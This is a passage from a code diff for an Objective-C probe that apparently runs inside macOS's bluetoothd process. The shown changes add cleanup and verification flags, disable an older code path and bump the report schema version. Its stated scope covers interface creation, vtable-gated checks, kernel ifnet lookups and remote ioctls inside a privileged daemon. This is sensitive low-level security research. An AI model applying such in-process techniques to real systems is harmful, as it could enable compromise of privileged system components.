+        @(targetStable));
+
+    BOOL postObservationCleanupComplete =
+        ![postObservation[@"createdInterfaceObservationAttempted"] boolValue] ||
+        [postObservation[
+            @"createdInterfaceObservationServiceReleased"] boolValue];
+    BOOL membershipCleanupComplete = !multicastAttempted || membershipAbsent;
+    BOOL cleanupComplete = membershipCleanupComplete &&
+        (!socketOpened || socketClosed) && postObservationCleanupComplete;
+    BOOL consumptionProved = preparationPassed && controlBranchExact &&
+        callbackResultExact && membershipAbsent && indexIdentityStable &&
+        socketClosed && postObserved && ifnetStable && fieldStable &&
+        rawStable && targetStable && cleanupComplete;
+    CND_SCHEMA10_SET("callbackConsumptionPostObservationCleanupComplete",
+        @(postObservationCleanupComplete));
+    CND_SCHEMA10_SET("callbackConsumptionCleanupComplete",
+        @(cleanupComplete));
+    CND_SCHEMA10_SET("callbackConsumptionProved", @(consumptionProved));
+    CND_SCHEMA10_SET("callbackConsumptionEvidenceClass",
+        consumptionProved ? @"physical-proved" : @"physical-negative");
+#undef CND_SCHEMA10_SET
+    return consumptionProved;
+
+#if 0
+    /* Schema 9 name-based implementation. Kept out of the build so retained
+     * reports remain understandable while schema 10 withdraws the path. */
     _Static_assert(
         CND_BT_SELECTOR_MULTICAST_REQUEST_OFFSET + sizeof(struct ifreq) <=
             CND_BT_SELECTOR_PAYLOAD_OFFSET,
@@ -2747,6 +3276,7 @@ static BOOL CNDPhysicalBluetoothSelectorConsumeStockCallback(
                 targetConnection, expectedInterfaceObject)];
     }
     return consumptionProved;
+#endif
 }
 
 static BOOL CNDPhysicalBluetoothSelectorAuthorizationGate(
@@ -2817,7 +3347,7 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     NSData *macData = [NSData dataWithBytes:mac length:sizeof(mac)];
     NSMutableDictionary<NSString *, id> *report = [@{
         @"schema": @CND_BT_SELECTOR_SCHEMA,
-        @"schemaVersion": @9,
+        @"schemaVersion": @10,
         @"evidenceClass": @"implemented",
         @"claimScope":
             @"bounded bluetoothd target-resident IOUserEthernet selector-0 interface creation, exact-vtable-gated read-only lifecycle timeline, exact ifnet name/unit/head lookup join, pristine remote-ifreq readback-gated ioctls, stock if_check_multi observation, ENXIO-only BSD attachment readiness, paired stock-callback consumption, and connection-close teardown only",
@@ -3527,7 +4057,7 @@ void CNDPhysicalBluetoothIOUserEthernetSelectorProbeRun(
             &gCNDPhysicalBluetoothSelectorProbeRunning, 0, 1)) {
         NSDictionary *report = @{
             @"schema": @CND_BT_SELECTOR_SCHEMA,
-            @"schemaVersion": @9,
+            @"schemaVersion": @10,
             @"evidenceClass": @"not-run",
             @"result": @"refused-already-running",
         };
